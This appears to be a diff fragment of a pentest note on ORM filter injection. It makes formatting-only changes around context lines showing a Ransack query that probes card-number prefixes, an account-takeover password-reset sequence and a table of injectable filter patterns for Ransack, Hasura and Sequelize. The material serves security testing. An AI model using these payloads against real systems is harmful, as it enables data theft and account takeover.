@@ -89,6 +89,7 @@ GET /api/v1/users?q[payment_profiles_card_number_start]=4111 HTTP/1.1
 **CONFIRM:** `GET /api/v1/users?q[id_eq]=1` → filtered response confirms Ransack active.
 
 **EXPLOIT — ATO:**
+
 ```
 POST /api/v1/password/reset HTTP/1.1
 {"email": "victim@target.example.com"}
@@ -101,7 +102,7 @@ POST /api/v1/password/update HTTP/1.1
 ## Other Vulnerable ORMs
 
 | ORM | Pattern | Notes |
-| -----|---------|-------|
+| ----- | --------- | ------- |
 | Rails Ransack (< 4.0.0) | `q[field_start]=a` | Default allows all attrs/associations |
 | Hasura (GraphQL) | `{field: {_like: "a%"}}` | Check permission rules on columns |
 | Old Sequelize (Node.js) | `{"field": {"$like": "a%"}}` | Operator injection via JSON |
